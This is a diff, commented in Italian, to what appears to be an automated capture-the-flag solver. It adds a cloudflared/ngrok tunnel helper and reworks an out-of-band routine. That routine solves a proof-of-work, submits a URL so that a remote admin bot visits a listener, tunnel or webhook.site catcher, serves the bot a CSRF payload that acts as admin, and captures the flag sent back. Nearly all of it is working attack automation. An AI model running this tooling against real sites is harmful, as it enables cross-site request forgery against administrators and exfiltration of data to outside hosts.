@@ -958,6 +958,41 @@ def _local_catcher(port=8000, payload=""):
     return hits, srv.shutdown
 
 
+def _tunnel(port):
+    """Se c'e' cloudflared (o ngrok) installato, apre un tunnel PUBBLICO verso la porta
+    LOCALE: il bot remoto arriva al nostro listener senza catcher di terzi. cloudflared
+    'quick tunnel' non richiede account. -> (url_pubblico, stop_fn) o (None, None)."""
+    import subprocess
+    import shutil
+    if shutil.which("cloudflared"):
+        cmd = ["cloudflared", "tunnel", "--url", f"http://localhost:{port}", "--no-autoupdate"]
+        pat = re.compile(r'https://[a-z0-9.\-]+\.trycloudflare\.com')
+    elif shutil.which("ngrok"):
+        cmd = ["ngrok", "http", str(port), "--log=stdout"]
+        pat = re.compile(r'https://[a-z0-9.\-]+\.ngrok[a-z0-9.\-]*')
+    else:
+        return None, None
+    try:
+        p = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
+    except Exception:
+        return None, None
+    found = [None]
+
+    def _read():
+        for line in p.stdout:
+            m = pat.search(line)
+            if m and not found[0]:
+                found[0] = m.group(0)
+
+    threading.Thread(target=_read, daemon=True).start()
+    for _ in range(40):                       # ~20s per far spuntare l'URL del tunnel
+        if found[0]:
+            return found[0], p.terminate
+        time.sleep(0.5)
+    p.terminate()
+    return None, None
+
+
 def _oob_auto(site, form, pf, myurl, got, wait=30):
     """Cuore dell'OOB (sessione gia' pronta): risolve la POW, sceglie dove far arrivare
     il bot (listener locale se stessa rete, altrimenti webhook.site) se non gli dai un
@@ -972,30 +1007,41 @@ def _oob_auto(site, form, pf, myurl, got, wait=30):
                   if f["action"] != form["action"]
                   and any(n and (_MONEY_RE.search(n) or ty == "number")
                           for n, ty, _ in f["fields"])), None)
-    hits, stop, uuid, payload = None, None, None, ""
+    hits, stop, uuid, payload, tstop = None, None, None, "", None
     if not myurl:
         host = urllib.parse.urlsplit(site).netloc.split(":")[0]
         same, mine, chall = _same_network(host)
+        # PREFERENZA: listener LOCALE (il catch resta nel nostro processo -> zero rate-limit).
+        base = None
         if same:
+            base = f"http://{mine}:8000"
+            print(f"      [AUTO] stessa rete ({chall}): listener locale")
+        else:                                 # challenge pubblica: bridge il locale con un tunnel
+            turl, tstop = _tunnel(8000)
+            if turl:
+                base = turl.rstrip("/")
+                print(f"      [AUTO] tunnel locale (nessun catcher esterno) -> {base}")
+        if base:
+            myurl = base + "/flag"
+            payload = _oob_payload(sform, _LOGIN_USER, base + "/ok") if sform else ""
             try:
-                myurl = f"http://{mine}:8000/flag"
-                payload = _oob_payload(sform, _LOGIN_USER, f"http://{mine}:8000/ok") if sform else ""
                 hits, stop = _local_catcher(8000, payload)
-                print(f"      [AUTO] stessa rete ({chall}): listener locale -> {myurl}")
             except Exception as e:
-                myurl = ""
-                print(f"      [AUTO] porta 8000 occupata ({e}); uso webhook.site")
-        if not myurl:
+                print(f"      [AUTO] porta 8000 occupata ({e})")
+                myurl, hits = "", None
+        if not myurl:                         # ultima spiaggia: catcher esterno webhook.site
             uuid, myurl = _webhook_new()
             if not myurl:
-                print("      [AUTO] webhook.site non raggiungibile: passa un tuo URL -> "
-                      f"./solver oob '{site}' <tuo-url>")
+                print("      [AUTO] nessun listener/tunnel e webhook.site non raggiungibile:"
+                      f" passa un tuo URL -> ./solver oob '{site}' <tuo-url>")
                 return got
-            print(f"      [AUTO] challenge pubblica: webhook.site -> {myurl}")
+            print(f"      [AUTO] fallback webhook.site -> {myurl}")
             payload = _oob_payload(sform, _LOGIN_USER, myurl) if sform else ""
-            if payload and _webhook_set_response(uuid, payload):
-                print(f"      [AUTO] payload CSRF armato (colpisce /{sform['action'].split('/')[-1]} "
-                      f"come admin -> {_LOGIN_USER})")
+            if payload:
+                _webhook_set_response(uuid, payload)
+        if payload:
+            print(f"      [AUTO] payload CSRF armato (colpisce /{sform['action'].split('/')[-1]} "
+                  f"come admin -> {_LOGIN_USER})")
     _, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
     print(f"      [AUTO] POW ok (schema={scheme}); inviato url -> {_logic_signal(bb) or 'inviato'}")
     print(f"      [AUTO] aspetto il bot (max ~{wait * 6}s)...")
@@ -1017,6 +1063,8 @@ def _oob_auto(site, form, pf, myurl, got, wait=30):
             break
     if stop:
         stop()
+    if tstop:
+        tstop()
     if got:
         print(f"\n      [AUTO] FLAG: {next(iter(got))}")
         return got
